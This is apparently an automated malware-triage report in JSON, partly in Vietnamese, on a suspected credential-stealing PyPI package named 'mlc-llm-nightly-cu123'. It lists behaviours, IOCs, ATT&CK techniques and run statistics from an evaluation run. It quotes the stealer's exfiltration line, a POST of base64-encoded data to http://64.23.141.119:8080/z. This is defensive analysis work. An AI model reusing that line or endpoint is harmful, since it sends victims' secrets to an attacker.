@@ -1,0 +1,158 @@
+{
+  "package": {
+    "name": "mlc-llm-nightly-cu123",
+    "version": "9.9.9",
+    "sha256": "734e73caea9f896cd6125822f6df120d96f0fc4de4b940df68023be2243eb2b6",
+    "files_count": 12
+  },
+  "verdict": {
+    "label": "suspicious",
+    "confidence": "low"
+  },
+  "family": {
+    "name": "byted_dast",
+    "behavior_type": "stealer",
+    "confidence": "medium",
+    "sources": [
+      "giống mẫu 2024-11-05-nerst-v99.7",
+      "giống mẫu 2024-11-05-nurst-v99.7",
+      "giống mẫu 2024-11-06-macque-v99.7"
+    ]
+  },
+  "behaviors": [
+    {
+      "description": "Lớp cài đặt trong setup.py tự chạy mã khi cài gói. Trong run.py: thu thập thông tin máy (hostname, hệ điều hành, IP, thư mục) và biến môi trường, token và file chứa tài khoản rồi gửi ra ngoài tới máy chủ bên ngoài và qua truy vấn DNS (64.23.141.119)",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "src/pipofftheoldblock/run.py",
+        "line": 55,
+        "snippet": "req = urllib.request.Request(\"http://64.23.141.119:8080/z\", data=b64encode(data), method=\"POST\")"
+      },
+      "evidence_ids": [
+        "E9",
+        "E10",
+        "E12",
+        "E13",
+        "E11"
+      ],
+      "added_by": "agent"
+    },
+    {
+      "description": "Gửi hostname ra ngoài qua URL http://64.23.141.119:8080/z.",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "src/pipofftheoldblock/run.py",
+        "line": 55,
+        "snippet": "req = urllib.request.Request(\"http://64.23.141.119:8080/z\", data=b64encode(data), method=\"POST\")"
+      },
+      "evidence_ids": [
+        "E5"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "url",
+      "value": "http://64.23.141.119:8080/z",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "src/pipofftheoldblock/run.py",
+        "line": 55
+      }
+    },
+    {
+      "type": "ip",
+      "value": "64.23.141.119",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "src/pipofftheoldblock/run.py",
+        "line": 55
+      },
+      "added_by": "agent"
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1041",
+      "name": "Exfiltration Over C2 Channel",
+      "evidence": "static_facts: rule T1041 tại src/pipofftheoldblock/run.py:55",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1048.003",
+      "name": "Exfiltration Over Alternative Protocol: Exfiltration Over Unencrypted Non-C2 Protocol",
+      "evidence": "static_facts: rule T1048.003 tại src/pipofftheoldblock/run.py:51",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.006",
+      "name": "Command and Scripting Interpreter: Python",
+      "evidence": "static_facts: rule T1059.006 tại setup.py:7",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1082",
+      "name": "System Information Discovery",
+      "evidence": "static_facts: rule T1082 tại src/pipofftheoldblock/run.py:12",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1552.001",
+      "name": "Unsecured Credentials: Credentials In Files",
+      "evidence": "static_facts: rule T1552.001 tại src/pipofftheoldblock/run.py:24",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "",
+  "yara_test": {
+    "tpr": null,
+    "fpr": null
+  },
+  "unknowns": [
+    "mô hình kết luận malicious nhưng chỉ dựa vào dấu hiệu chung (khả năng đọc file, gọi mạng, URL, regex triage); hạ xuống suspicious/low"
+  ],
+  "stats": {
+    "steps": 7,
+    "tool_calls": 6,
+    "tool_errors": 0,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 21309,
+    "seconds": 34.95,
+    "ram_peak_mb": 460.2,
+    "ram_agent_peak_mb": 128.6,
+    "ram_source": "psutil",
+    "llm_ram_mb": 0.0,
+    "llm_vram_mb": 4541.3,
+    "attack_added": 5,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 1,
+    "final_revisions": 1,
+    "early_stop": false,
+    "forced_final": true,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 0,
+    "triage_blocked": 0,
+    "verify_targets": 1,
+    "verify": "before_final",
+    "verdict_before_check": "suspicious",
+    "model_verdict": "malicious",
+    "floor_reasons": [],
+    "post_tools": [
+      "fuzzy_similarity"
+    ],
+    "verdict_unsupported": true,
+    "evidence_items": 20,
+    "package_subdir": "tmp/tmph__9otkb/mlc-llm-nightly-cu123/mlc_llm_nightly_cu123-9.9.9"
+  },
+  "log_file": "eval/results/20261231_chinhthuc-200x3/logs/20261231_022525_719487_2025-01-19-mlc-llm-nightly-cu123-v9.9.9.jsonl"
+}
